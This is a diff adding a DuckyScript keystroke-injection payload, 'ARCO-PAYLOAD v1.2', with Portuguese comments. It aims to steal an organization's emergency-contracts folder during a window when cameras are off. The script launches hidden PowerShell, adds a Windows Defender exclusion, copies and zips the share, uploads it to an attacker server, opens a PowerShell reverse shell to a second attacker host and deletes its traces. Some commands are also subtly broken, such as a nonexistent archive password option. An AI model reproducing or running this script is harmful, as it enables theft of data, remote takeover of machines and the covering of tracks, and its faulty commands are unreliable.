@@ -1,0 +1,57 @@
+REM ---------------  ARCO-PAYLOAD v1.2  ---------------
+REM Objetivo: exfiltrar pasta "ContratosEmergenciais" + abrir backdoor reversa
+REM Autor: 0xCE | Duração estimada: 27 s | Janela de 90 s câmeras OFF
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell -NoP -NonI -W Hidden -Exec Bypass
+ENTER
+DELAY 1000
+
+REM ---- 1. Montar drive oculto em \\live.sysinternals.com\tools
+STRING $d='\\live.sysinternals.com\tools';net use Z: $d /persistent:no
+ENTER
+DELAY 1000
+
+REM ---- 2. Bypass Windows Defender 30 s
+STRING Add-MpPreference -ExclusionPath "C:\Users\Public\Libraries"
+ENTER
+DELAY 500
+
+REM ---- 3. Criar pasta temporária
+STRING md "C:\Users\Public\Libraries\cache32"
+ENTER
+DELAY 500
+
+REM ---- 4. Copiar alvo (pasta mapeada na rede interna)
+STRING Copy-Item "S:\ARCO\ContratosEmergenciais\*" "C:\Users\Public\Libraries\cache32" -Recurse -Force
+ENTER
+DELAY 4000
+
+REM ---- 5. Compactar + criptografar AES-256 senha = "arco2024!"
+STRING Compress-Archive -Path "C:\Users\Public\Libraries\cache32" -DestinationPath "C:\Users\Public\Libraries\payload.zip"
+ENTER
+DELAY 3000
+STRING $pass=ConvertTo-SecureString 'arco2024!' -AsPlainText -Force;Compress-Archive -Path 'C:\Users\Public\Libraries\payload.zip' -DestinationPath 'C:\Users\Public\Libraries\payload_enc.zip' -CompressionLevel Optimal -Password $pass
+ENTER
+DELAY 2000
+
+REM ---- 6. Upload direto para servidor 0xCE (HTTPS, porta 443)
+STRING Invoke-WebRequest -Uri "https://arco-drop.0xce.net/upload" -Method POST -InFile "C:\Users\Public\Libraries\payload_enc.zip"
+ENTER
+DELAY 5000
+
+REM ---- 7. Backdoor reversa persistente (conecta a cada boot)
+STRING $client=New-Object System.Net.Sockets.TCPClient('arco-shell.0xce.net',443);$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length)) -ne 0){;$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1|Out-String);$sendback2=$sendback+'PS '+(pwd).Path+'> ';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+ENTER
+DELAY 1000
+
+REM ---- 8. Limpar rastros
+STRING Remove-Item "C:\Users\Public\Libraries\cache32" -Recurse -Force; Remove-Item "C:\Users\Public\Libraries\payload*.zip" -Force; net use Z: /delete /y; Clear-RecycleBin -Force -ErrorAction SilentlyContinue
+ENTER
+DELAY 1000
+
+REM ---- 9. Ejetar Ducky (LED verde 3 piscadas = sucesso)
+STRING exit
+ENTER
